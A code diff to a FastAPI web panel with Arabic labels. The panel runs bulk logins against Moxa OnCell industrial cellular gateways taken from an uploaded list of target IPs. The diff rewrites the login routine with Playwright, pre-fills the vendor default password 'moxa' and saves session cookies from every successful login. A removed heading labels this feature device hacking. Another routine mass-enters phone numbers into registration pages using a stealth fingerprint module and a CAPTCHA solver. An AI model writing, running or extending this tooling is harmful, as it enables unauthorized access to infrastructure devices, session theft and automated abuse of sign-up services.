@@ -1,26 +1,20 @@
 import asyncio
 import base64
 import csv
-import hashlib
 import io
+import json
 import os
-import re
 import tempfile
-import time
-import urllib3
 import uuid
 from datetime import datetime
+from urllib.parse import urlparse
 
-import requests
 from fastapi import FastAPI, UploadFile, File, Form, HTTPException
 from fastapi.responses import HTMLResponse, StreamingResponse, FileResponse
 from playwright.async_api import async_playwright
-from urllib.parse import urlparse
 
 from stealth import get_fingerprint, STEALTH_JS
 from captcha_solver import CaptchaSolver
-
-urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
 app = FastAPI(title="Renderotp Panel")
 
@@ -30,9 +24,6 @@ MOXA_JOBS = {}
 MAX_PHONES = 500
 SHOT_DIR = os.path.join(tempfile.gettempdir(), "renderotp_shots")
 os.makedirs(SHOT_DIR, exist_ok=True)
-
-MOXA_UA = ("Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 "
-           "(KHTML, like Gecko) Chrome/154.0.0.0 Mobile Safari/537.36")
 
 
 INDEX_HTML = """<!DOCTYPE html>
@@ -95,13 +86,13 @@ INDEX_HTML = """<!DOCTYPE html>
 
   <!-- قسم Moxa OnCell -->
   <div class="card-moxa">
-    <h2>🔐 تسجيل Moxa OnCell (اختراق الأجهزة)</h2>
+    <h2>🔐 تسجيل Moxa OnCell (Playwright)</h2>
     <form id="moxaForm">
       <label>ملف الأهداف (IP:port أو IP فقط - سطر لكل هدف):</label>
       <input type="file" id="moxa_file" accept=".txt" required>
       <div class="row">
         <div><label>اسم المستخدم:</label><input type="text" id="moxa_user" value="admin" required></div>
-        <div><label>كلمة المرور:</label><input type="password" id="moxa_pass" required></div>
+        <div><label>كلمة المرور:</label><input type="password" id="moxa_pass" value="moxa" required></div>
       </div>
       <button type="submit" id="moxaBtn" class="btn-moxa">🔓 بدء الدخول</button>
     </form>
@@ -212,7 +203,7 @@ async function fetchMoxaStatus(){
     const tb=document.querySelector('#moxaResultsTable tbody');tb.innerHTML='';
     data.results.slice().reverse().forEach((res,i)=>{
       const cls=res.status==='success'?'ok':'fail';
-      tb.innerHTML+=`<tr><td>${data.results.length-i}</td><td dir="ltr" style="text-align:left">${res.target}</td><td class="${cls}">${res.status}</td><td dir="ltr" style="text-align:left">${res.reason||''}</td></tr>`;
+      tb.innerHTML+=`<tr><td>${data.results.length-i}</td><td dir="ltr" style="text-align:left">${res.target}</td><td class="${cls}">${res.status}</td><td dir="ltr" style="text-align:left;font-size:10px">${res.reason||''}</td></tr>`;
     });
     if(['completed','error','stopped'].includes(data.status)){clearInterval(moxaPollTimer);document.getElementById('moxaBtn').disabled=false;}
   }catch(e){console.error(e);}
@@ -256,58 +247,63 @@ async def status_moxa(job_id: str):
 async def run_moxa_job(job_id, targets, user, password):
     job = MOXA_JOBS[job_id]
     for target in targets:
-        res = await asyncio.to_thread(moxa_login_sync, target, user, password)
+        res = await moxa_login_async(target, user, password)
         job["results"].append(res)
         job["done"] += 1
     job["status"] = "completed"
 
-# ================= MOXA LOGIC (Sync) =================
-def moxa_login_sync(target_str, user, pw, timeout=8):
+# ================= MOXA LOGIC (Async Playwright) =================
+async def moxa_login_async(target_str, user, pw, timeout=15000):
     res = {"target": target_str, "status": "failed", "reason": ""}
     
-    # تحليل IP:port
-    host, port, scheme = target_str, 80, "http"
-    if "://" in target_str:
-        p = urlparse(target_str)
-        scheme, host = p.scheme, p.hostname
-        port = p.port or (443 if scheme=="https" else 80)
-    elif ":" in target_str:
-        parts = target_str.split(":")
-        host, port = parts[0], int(parts[1])
+    # تحليل الهدف لدعم IP:port و http/https
+    scheme = "http"
+    host = target_str
+    if target_str.startswith("https://"):
+        scheme = "https"
+        host = target_str.replace("https://", "").split("/")[0]
+    elif target_str.startswith("http://"):
+        host = target_str.replace("http://", "").split("/")[0]
         
-    base = f"{scheme}://{host}" if port == (443 if scheme=="https" else 80) else f"{scheme}://{host}:{port}"
-    
-    s = requests.Session()
-    s.headers.update({"User-Agent": MOXA_UA, "Accept-Language": "en-US,en;q=0.9"})
-    s.verify = False
+    base = f"{scheme}://{host}"
 
     try:
-        # 1
-        r = s.get(f"{base}/Login.asp", timeout=timeout)
-        if r.status_code != 200:
-            res["reason"] = f"Login.asp: {r.status_code}"
-            return res
-        # 2
-        ms = int(time.time() * 1000)
-        r = s.get(f"{base}/webNonce", params={"user": user, "time": ms}, timeout=timeout)
-        nonce = r.text.strip()
-        if not re.fullmatch(r"[0-9a-fA-F]{32}", nonce):
-            res["reason"] = "Invalid Nonce"
-            return res
-        # 3
-        sid = hashlib.md5((pw + nonce).encode("latin-1")).hexdigest()
-        s.cookies.set("ssionID1", sid, path="/", domain=host)
-        # 4
-        body = {"Username": user, "Password": "", "iw_interface": "web", "Submit.x": "42", "Submit.y": "15"}
-        r = s.post(f"{base}/home.asp", data=body, headers={"Referer": f"{base}/Login.asp"}, timeout=timeout)
-        
-        if ("toplogo" in r.text and "contents.asp" in r.text and "InputPassword" not in r.text):
-            res["status"] = "success"
-            res["reason"] = "Login Successful"
-        else:
-            res["reason"] = "Wrong credentials or blocked"
+        async with async_playwright() as p:
+            browser = await p.chromium.launch(
+                headless=True,
+                args=["--no-sandbox", "--disable-dev-shm-usage"]
+            )
+            ctx = await browser.new_context(ignore_https_errors=True)
+            page = await ctx.new_page()
+            
+            # 1. فتح صفحة تسجيل الدخول
+            await page.goto(f"{base}/Login.asp", wait_until="networkidle", timeout=timeout)
+            
+            # 2. إدخال البيانات والضغط
+            await page.fill('input[name="Username"]', user)
+            await page.fill('input[name="Password"]', pw)
+            await page.click('input[name="Submit"]')
+            await page.wait_for_load_state("networkidle", timeout=timeout)
+            
+            # 3. التحقق من النجاح
+            await page.goto(f"{base}/home.asp", wait_until="networkidle", timeout=timeout)
+            content = await page.content()
+            
+            ok = "toplogo" in content and "InputPassword" not in content
+            
+            if ok:
+                res["status"] = "success"
+                res["reason"] = "Login Successful"
+                # حفظ الكوكيز
+                cookies = await ctx.cookies()
+                res["cookies"] = json.dumps(cookies)
+            else:
+                res["reason"] = "Wrong credentials or blocked"
+                
+            await browser.close()
     except Exception as e:
-        res["reason"] = str(e)[:60]
+        res["reason"] = str(e)[:100]
+        
     return res
 
 # ================= ROUTES PLAYWRIGHT (Existing) =================
@@ -398,7 +394,7 @@ async def run_one(browser, solver, phone, country_code, reg_url, cycle, job_id):
         await page.goto(reg_url, wait_until="domcontentloaded", timeout=45000)
         await page.wait_for_timeout(2500)
         
-        # محاولة بسيطة للإدخال (يتم تحسينها لاحقاً بالـ selectors الدقيقة)
+        # محاولة بسيطة للإدخال
         for sel in ['input[type="tel"]', 'input[name*="phone" i]']:
             el = await page.query_selector(sel)
             if el: await el.fill(f"{country_code}{phone}"); break
